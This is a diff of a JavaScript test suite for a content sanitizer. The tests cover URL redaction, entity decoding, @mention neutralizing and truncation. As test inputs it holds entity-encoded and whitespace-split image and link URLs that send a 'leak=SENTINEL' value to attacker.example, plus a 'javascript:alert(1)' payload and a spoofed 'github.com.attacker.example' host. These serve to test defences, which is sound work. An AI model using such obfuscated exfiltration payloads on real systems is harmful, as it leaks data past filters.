@@ -59,11 +59,11 @@ describe("sanitize_content.cjs", () => {
       expect(sanitizeContent(sanitized, options)).toBe(sanitized);
     });
 
-    it("keeps normalized URLs in code only when the configured domain policy permits it", () => {
+    it("preserves literal URL entities in code only when the configured domain policy permits it", () => {
       process.env.GH_AW_ALLOWED_DOMAINS = "github.com";
       process.env.GH_AW_SAFE_OUTPUTS_URLS = "allowed-or-code-region";
       const encoded = "https:/&amp;amp;amp;amp;amp;ZeroWidthSpace;/outside.invalid";
-      expect(sanitizeContent(`\`${encoded}\` ${encoded}`)).toBe("`https://outside.invalid` (outside.invalid/redacted)");
+      expect(sanitizeContent(`\`${encoded}\` ${encoded}`)).toBe(`\`${encoded}\` (outside.invalid/redacted)`);
     });
   });
 
@@ -144,9 +144,9 @@ describe("sanitize_content.cjs", () => {
       expect(result).toBe("`@user1` and `@user2` are here");
     });
 
-    it("should not neutralize email addresses", () => {
+    it("should neutralize email autolinks separately from mentions", () => {
       const result = sanitizeContent("Contact email@example.com");
-      expect(result).toBe("Contact email@example.com");
+      expect(result).toBe("Contact email(at)example.com");
     });
 
     it("should neutralize @mentions with underscores", () => {
@@ -1549,8 +1549,8 @@ describe("sanitize_content.cjs", () => {
     });
 
     it("should not treat an @ in a protocol-relative query string as userinfo", () => {
-      const result = sanitizeContent("//github.com/repo?u=a@b.com");
-      expect(result).toContain("//github.com/repo?u=a@b.com");
+      const input = "[link](//github.com/repo?u=a@b.com)";
+      expect(sanitizeContent(input)).toBe(input);
     });
 
     it("should not corrupt // path segments inside an allowed absolute URL", () => {
@@ -1620,6 +1620,42 @@ describe("sanitize_content.cjs", () => {
       expect(result).toContain("(attacker.example/redacted)");
       expect(result).not.toContain("SENTINEL");
     });
+
+    it.each(["\t", "\r", "\n", "&#9;", "&Tab;", "&#13;", "&#10;", "&NewLine;"])("normalizes URL-ignored characters in destinations: %s", whitespace => {
+      for (const policy of ["allowed-only", "allowed-or-code-region"]) {
+        process.env.GH_AW_SAFE_OUTPUTS_URLS = policy;
+        for (const options of [{}, { deferMentions: true }, { allowedAliases: ["allowed"] }]) {
+          for (const input of [
+            `<img src="https&colon;&sol;${whitespace}&sol;attacker.example/p?leak=SENTINEL">`,
+            `<img src="java${whitespace}script:alert(1)">`,
+            `![x](<https&colon;&sol;${whitespace}&sol;attacker.example/p?leak=SENTINEL>)`,
+            `![x](https&colon;&sol;${whitespace}&sol;attacker.example/p?leak=SENTINEL)`,
+            `[x]: https&colon;&sol;${whitespace}&sol;attacker.example/p?leak=SENTINEL`,
+            ...(whitespace.startsWith("&") ? [`[x]: https://github.com${whitespace}.attacker.example/p?leak=SENTINEL`] : []),
+          ]) {
+            const result = sanitizeContent(input, options);
+            expect(result).toContain(input.includes("script") ? "(redacted)" : input.includes("github.com") ? "(github.com.attacker.example/redacted)" : "(attacker.example/redacted)");
+            expect(result).not.toContain("SENTINEL");
+          }
+        }
+      }
+    });
+
+    it("preserves prose whitespace and allowed image URLs", () => {
+      const input = 'first\tsecond\nthird <img src="https:/\t/github.com/path">';
+      expect(sanitizeContent(input)).toBe('first\tsecond\nthird <img src="https://github.com/path">');
+    });
+
+    it.each(["allowed-only", "allowed-or-code-region"])("preserves non-URL destination-like code under %s", policy => {
+      process.env.GH_AW_SAFE_OUTPUTS_URLS = policy;
+      const input = "```suggestion\narray](one\ntwo)\narray](<one\ttwo>)\n```";
+      expect(sanitizeContent(input)).toBe(input);
+    });
+
+    it("handles many unclosed destination openers without quadratic rescans", () => {
+      const input = "](".repeat(20000);
+      expect(sanitizeContent(input)).toBe(input);
+    }, 3000);
 
     it("should redact a spoofed host split by a newline, which URL parsers discard", () => {
       const result = sanitizeContent('<img src="//github.com\nA@attacker.example/p.gif?leak=SENTINEL">');
@@ -2112,6 +2148,51 @@ describe("sanitize_content.cjs", () => {
   });
 
   describe("content truncation", () => {
+    it("uses safe defaults for invalid length and line limits", async () => {
+      const { applyTruncation, sanitizeContentCore } = await import("./sanitize_content_core.cjs");
+      const content = "x".repeat(524289);
+      const manyLines = Array(65001).fill("x").join("\n");
+      for (const limit of [0, -1, 1.5, NaN, Infinity, "100", {}, Number.MAX_SAFE_INTEGER + 1]) {
+        expect(applyTruncation(content, limit)).toBe("x".repeat(524288) + "\n[Content truncated due to length]");
+        expect(applyTruncation("a\nb", 100, limit)).toBe("a\nb");
+        expect(sanitizeContentCore("a\nb", limit, undefined, limit)).toBe("a\nb");
+        const truncatedByLines = applyTruncation(manyLines, 1000000, limit);
+        expect(truncatedByLines).toContain("[Content truncated due to line count]");
+        expect(truncatedByLines.split("\n")).toHaveLength(65001);
+      }
+      expect(applyTruncation(null)).toBe("");
+      expect(
+        applyTruncation({
+          toString: () => {
+            throw new Error("unexpected coercion");
+          },
+        })
+      ).toBe("");
+      expect(applyTruncation("a\nb\nc", 100, 2)).toBe("a\nb\n[Content truncated due to line count]");
+    });
+
+    it.each([{ allowedAliases: ["author"] }, { deferMentions: true }])("removes complete comments before truncation with options %o", options => {
+      const content = "Visible summary\n<!--" + "x".repeat(100) + "-->\nCritical results";
+      expect(sanitizeContent(content, { ...options, maxLength: 50 })).toBe("Visible summary\n\nCritical results");
+    });
+
+    it.each([NaN, Infinity, -1, 1.5, "10", {}])("fails closed for invalid mention limits: %o", limit => {
+      expect(sanitizeContent("fixes #1", { maxBotMentions: limit })).toBe("`fixes #1`");
+      expect(sanitizeContent("@author", { allowedAliases: ["author"], maxMentions: limit })).toBe("`@author`");
+    });
+
+    it("fails closed for zero and invalid mention limits when alias history is pre-seeded", () => {
+      for (const limit of [0, NaN, -1, 1.5, "invalid", {}]) {
+        const allowedAliasesSeen = new Set(["author"]);
+        expect(sanitizeContent("@author", { allowedAliases: ["author"], maxMentions: limit, allowedAliasesSeen })).toBe("`@author`");
+      }
+    });
+
+    it("preserves valid zero and positive mention limits", () => {
+      expect(sanitizeContent("fixes #1 fixes #2", { maxBotMentions: 1 })).toBe("fixes #1 `fixes #2`");
+      expect(sanitizeContent("@author", { allowedAliases: ["author"], maxMentions: 0 })).toBe("`@author`");
+    });
+
     it("should truncate content exceeding max length", () => {
       const longContent = "x".repeat(600000);
       const result = sanitizeContent(longContent);
@@ -2836,6 +2917,15 @@ describe("sanitize_content.cjs", () => {
   });
 
   describe("HTML entity decoding for @mention bypass prevention", () => {
+    it.each(['<img src="https&colon;//attacker.example/path">', "<img src=https&colon;&sol;&sol;attacker.example/p>", "![x](https&amp;colon;//attacker.example/a.png)", "see https&colon;//attacker&period;example/x"])(
+      "decodes ASCII named entities before URL filtering: %s",
+      input => {
+        const result = sanitizeContent(input);
+        expect(result).not.toMatch(/attacker\.example\/(?!redacted)/);
+        expect(result).toContain("(attacker.example/redacted)");
+      }
+    );
+
     it("should decode &commat; and neutralize resulting @mention", () => {
       const result = sanitizeContent("Please review &commat;pelikhan");
       expect(result).toBe("Please review `@pelikhan`");
@@ -2933,6 +3023,14 @@ describe("sanitize_content.cjs", () => {
       // to prevent bypasses, then the @mention gets neutralized properly.
       const result = sanitizeContent("`&commat;user`");
       expect(result).toBe("`@user`");
+    });
+
+    it("preserves literal entities in code under the code-region URL policy", () => {
+      process.env.GH_AW_SAFE_OUTPUTS_URLS = "allowed-or-code-region";
+      const input = '`&colon; &amp; &#58;` and &colon;\n```suggestion\nconst value = "&colon;&amp;&#58;";\n```';
+      for (const options of [{}, { deferMentions: true }, { allowedAliases: ["allowed"] }]) {
+        expect(sanitizeContent(input, options)).toBe('`&colon; &amp; &#58;` and :\n```suggestion\nconst value = "&colon;&amp;&#58;";\n```');
+      }
     });
 
     it("should preserve legitimate URLs after entity decoding", () => {
